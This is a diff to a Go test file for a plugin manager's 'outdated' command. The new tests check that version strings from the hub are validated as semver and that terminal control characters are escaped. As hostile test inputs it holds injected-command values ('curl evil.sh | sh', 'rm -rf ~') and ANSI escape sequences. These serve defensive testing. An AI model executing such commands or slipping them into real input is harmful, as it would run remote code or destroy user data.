@@ -221,8 +221,8 @@ func TestOutdated_LookupErrorIsReportedAndReturned(t *testing.T) {
 	}
 
 	report, err := runOutdated(t, hub, OutdatedOptions{})
-	if err == nil || !strings.Contains(err.Error(), "could not check acme/down") {
-		t.Fatalf("expected an error naming acme/down, got %v", err)
+	if !errors.Is(err, ErrHubLookup) || !strings.Contains(err.Error(), "could not check acme/down") {
+		t.Fatalf("expected ErrHubLookup naming acme/down, got %v", err)
 	}
 	got := byName(report)
 	if p := got["acme/down"]; p.Status != StatusError || p.Error != "connection refused" {
@@ -261,24 +261,92 @@ func TestOutdated_NamedPlugins(t *testing.T) {
 		t.Errorf("expected only acme/y to be checked once, got %+v (calls %v)", report, hub.calls)
 	}
 
-	if _, err := runOutdated(t, hub, OutdatedOptions{Plugins: []string{"acme/missing"}}); err == nil ||
+	if _, err := runOutdated(t, hub, OutdatedOptions{Plugins: []string{"acme/missing"}}); !errors.Is(err, ErrNotInstalled) ||
 		!strings.Contains(err.Error(), "acme/missing is not installed") {
-		t.Errorf("expected a not-installed error, got %v", err)
+		t.Errorf("expected ErrNotInstalled, got %v", err)
 	}
 }
 
-func TestOutdated_LegacyEntryWithoutCoordinate(t *testing.T) {
-	entry := pinned("acme/x", "1.0.0")
-	entry.Coordinate = ""
-	setupOutdatedManifest(t, []manifest.Plugin{entry})
-	hub := &stubHub{details: map[string]*oci.PluginDetail{"acme/x": hubRecord("acme/x", hubPin, "1.1.0", "1.0.0")}}
+func TestOutdated_EntryWithoutCoordinateIsSkipped(t *testing.T) {
+	// A GitHub Releases install is named owner/repo and has no coordinate.
+	// The hub has an unrelated plugin under the same name, which must not
+	// be looked up or suggested.
+	setupOutdatedManifest(t, []manifest.Plugin{{Name: "acme/x", Version: "1.0.0", BinaryPath: "x"}})
+	hub := &stubHub{details: map[string]*oci.PluginDetail{"acme/x": hubRecord("acme/x", hubPin, "9.0.0")}}
 
-	report, err := runOutdated(t, hub, OutdatedOptions{})
+	report, err := runOutdated(t, hub, OutdatedOptions{ExitCode: true})
 	if err != nil {
 		t.Fatalf("outdated: %v", err)
 	}
-	if report[0].Status != StatusUpdateAvailable {
-		t.Errorf("expected the name to be used as the coordinate, got %+v", report[0])
+	if report[0].Status != StatusNotFromHub || report[0].Latest != "" {
+		t.Errorf("expected the entry to be skipped, got %+v", report[0])
+	}
+	if len(hub.calls) != 0 {
+		t.Errorf("expected no hub lookup, got %v", hub.calls)
+	}
+
+	var buf bytes.Buffer
+	_ = outdated(context.Background(), &buf, hub, OutdatedOptions{})
+	if !strings.Contains(buf.String(), "not from grc.store (not checked)") || strings.Contains(buf.String(), "pvtr install") {
+		t.Errorf("expected a not-checked row and no install advice, got:\n%s", buf.String())
+	}
+}
+
+func TestOutdated_RejectsNonSemverLatest(t *testing.T) {
+	for _, latest := range []string{"1.2.0; curl evil.sh | sh", "\x1b[2J1.2.0", "latest", "1.2.0 && rm -rf ~"} {
+		t.Run(latest, func(t *testing.T) {
+			setupOutdatedManifest(t, []manifest.Plugin{pinned("acme/x", "1.0.0")})
+			hub := &stubHub{details: map[string]*oci.PluginDetail{"acme/x": hubRecord("acme/x", hubPin, latest)}}
+
+			var buf bytes.Buffer
+			err := outdated(context.Background(), &buf, hub, OutdatedOptions{ExitCode: true})
+			if !errors.Is(err, ErrHubLookup) || errors.Is(err, ErrUpdatesAvailable) {
+				t.Errorf("expected only ErrHubLookup, got %v", err)
+			}
+			out := buf.String()
+			if strings.Contains(out, "pvtr install") || strings.Contains(out, "\x1b") {
+				t.Errorf("hub text reached the output unescaped or as a command:\n%q", out)
+			}
+			if !strings.Contains(out, "not valid semver") {
+				t.Errorf("expected the rejection to be explained, got:\n%s", out)
+			}
+		})
+	}
+}
+
+func TestOutdated_HubTextIsEscaped(t *testing.T) {
+	setupOutdatedManifest(t, []manifest.Plugin{pinned("acme/x", "1.0.0"), pinned("acme/down", "1.0.0")})
+	hub := &stubHub{
+		details: map[string]*oci.PluginDetail{"acme/x": hubRecord("acme/x", "keyless:\x1b[31mevil", "1.0.0")},
+		errs:    map[string]error{"acme/down": errors.New("bad gateway \x1b]0;pwned\x07")},
+	}
+
+	var buf bytes.Buffer
+	_ = outdated(context.Background(), &buf, hub, OutdatedOptions{})
+	out := buf.String()
+	if strings.ContainsAny(out, "\x1b\x07") {
+		t.Errorf("control characters from the hub reached the output:\n%q", out)
+	}
+	for _, want := range []string{`"keyless:\x1b[31mevil"`, `"bad gateway \x1b]0;pwned\a"`} {
+		if !strings.Contains(out, want) {
+			t.Errorf("expected the hub text quoted as %s, got:\n%s", want, out)
+		}
+	}
+}
+
+func TestOutdated_UpdatesAndLookupFailureBothReported(t *testing.T) {
+	setupOutdatedManifest(t, []manifest.Plugin{pinned("acme/old", "1.0.0"), pinned("acme/down", "1.0.0")})
+	hub := &stubHub{
+		details: map[string]*oci.PluginDetail{"acme/old": hubRecord("acme/old", hubPin, "2.0.0", "1.0.0")},
+		errs:    map[string]error{"acme/down": errors.New("timeout")},
+	}
+
+	report, err := runOutdated(t, hub, OutdatedOptions{ExitCode: true})
+	if !errors.Is(err, ErrHubLookup) || !errors.Is(err, ErrUpdatesAvailable) {
+		t.Errorf("expected the error to wrap both outcomes, got %v", err)
+	}
+	if byName(report)["acme/old"].Status != StatusUpdateAvailable {
+		t.Errorf("a failed lookup must not hide the update: %+v", report)
 	}
 }
 
@@ -305,9 +373,9 @@ func TestOutdated_Table(t *testing.T) {
 		"acme/moved  1.0.0      1.0.0   up to date",
 		"acme/old    1.0.0      1.2.0   update available",
 		"Update acme/old with: pvtr install acme/old@1.2.0",
-		"acme/moved: the hub's signer identity keyless:other differs from the one pinned at install",
+		`acme/moved: grc.store declares signer identity "keyless:other", which differs from the identity pinned at install`,
 		"acme/old: installed version 1.0.0 is no longer published on grc.store",
-		"acme/down: timeout",
+		`acme/down: "timeout"`,
 	} {
 		if !strings.Contains(out, want) {
 			t.Errorf("expected %q in:\n%s", want, out)
@@ -315,14 +383,22 @@ func TestOutdated_Table(t *testing.T) {
 	}
 }
 
-func TestOutdated_TableWarnsUpdateWillFail(t *testing.T) {
+func TestOutdated_TableIdentityChangeAdvice(t *testing.T) {
 	setupOutdatedManifest(t, []manifest.Plugin{pinned("acme/x", "1.0.0")})
 	hub := &stubHub{details: map[string]*oci.PluginDetail{"acme/x": hubRecord("acme/x", "keyless:new", "2.0.0", "1.0.0")}}
 
 	var buf bytes.Buffer
 	_ = outdated(context.Background(), &buf, hub, OutdatedOptions{})
-	if !strings.Contains(buf.String(), "this will fail") || !strings.Contains(buf.String(), "run pvtr uninstall acme/x first") {
-		t.Errorf("expected a warning that the update will fail, got:\n%s", buf.String())
+	out := buf.String()
+	if !strings.Contains(out, "Update acme/x with: pvtr install acme/x@2.0.0") ||
+		!strings.Contains(out, "install will enforce your pinned identity, so verify the rotation with the publisher before re-pinning") {
+		t.Errorf("expected the update and the pinned-identity advice, got:\n%s", out)
+	}
+	// Uninstalling drops the pin, so the hub's word alone must not prompt it.
+	for _, bad := range []string{"uninstall", "will fail"} {
+		if strings.Contains(out, bad) {
+			t.Errorf("advice should not mention %q, got:\n%s", bad, out)
+		}
 	}
 }
 
@@ -386,20 +462,13 @@ func TestOutdated_AgainstHubAPI(t *testing.T) {
 	}
 }
 
-func TestCompareSemver(t *testing.T) {
-	tests := []struct {
-		a, b string
-		want int
-	}{
-		{"1.10.0", "1.9.0", 1},
-		{"v1.2.0", "1.2.0", 0},
-		{"1.0.0", "1.0.1", -1},
-		{"1.0.0-rc.1", "1.0.0", -1},
-		{"nightly", "local", 1}, // not semver: string order
-	}
-	for _, tt := range tests {
-		if got := compareSemver(tt.a, tt.b); got != tt.want {
-			t.Errorf("compareSemver(%q, %q) = %d, want %d", tt.a, tt.b, got, tt.want)
+func TestIsSemver(t *testing.T) {
+	for v, want := range map[string]bool{
+		"1.2.0": true, "v1.2.0": true, "1.0.0-rc.1": true, "1.0.0+build.5": true,
+		"": false, "latest": false, "1.2.0;rm": false, "1.2.0 x": false, "\x1b[0m1.2.0": false,
+	} {
+		if got := isSemver(v); got != want {
+			t.Errorf("isSemver(%q) = %v, want %v", v, got, want)
 		}
 	}
 }
